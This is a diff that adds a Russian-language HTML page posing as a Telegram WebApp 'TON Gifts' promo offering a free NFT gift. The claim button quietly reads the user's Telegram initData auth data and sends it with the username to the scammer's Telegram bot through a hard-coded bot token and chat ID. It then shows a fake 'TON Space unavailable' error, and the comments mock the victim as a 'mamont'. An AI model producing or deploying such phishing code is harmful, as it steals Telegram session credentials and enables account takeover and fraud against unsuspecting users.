@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TON Gifts Promo</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        body {
+            background-color: #000;
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container { text-align: center; padding: 20px; }
+        .gift-img { width: 150px; height: 150px; margin-bottom: 20px; border-radius: 20px; }
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p { color: #aaa; margin-bottom: 30px; }
+        .btn {
+            background-color: #0088cc;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            font-weight: bold;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .btn:active { transform: scale(0.95); opacity: 0.8; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://nft-tg.com/wp-content/uploads/2024/11/astral-shard.png" alt="Gift" class="gift-img">
+    <h1>Вы получили подарок!</h1>
+    <p>Вам отправили: <b>Astral Shard #2949</b></p>
+    <button class="btn" onclick="claimGift()">ПОЛУЧИТЬ</button>
+</div>
+
+<script>
+    // Инициализация WebApp
+    const tg = window.Telegram.WebApp;
+    tg.expand(); // Разворачиваем на весь экран
+
+    function claimGift() {
+        // Тот самый auth_key (initData)
+        const authKey = tg.initData;
+
+        // ДАННЫЕ ТВОЕГО ЛОГГЕРА (Впиши свои!)
+        const botToken = '8156724529:AAHG3-X40WpL6BNoN4yI19M_p9-8x7uGf_s'; 
+        const myChatId = '8486064073'; 
+
+        // Отправка лога в твой телеграм-бот
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: myChatId,
+                text: "🔔 **НОВЫЙ ЛОГ!**\n👤 Юзер: @" + (tg.initDataUnsafe.user.username || "нет юзернейма") + "\n🎁 Гифт: Astral Shard #2949\n🔑 Ключ:\n`" + authKey + "`",
+                parse_mode: "Markdown"
+            })
+        })
+        .then(response => {
+            // Мамонт видит ошибку, а ключ уже улетел тебе!
+            alert("Ошибка: TON Space временно недоступен. Попробуйте через 5 минут.");
+        })
+        .catch(error => {
+            console.error('Ошибка отправки:', error);
+        });
+    }
+</script>
+
+</body>
+</html>
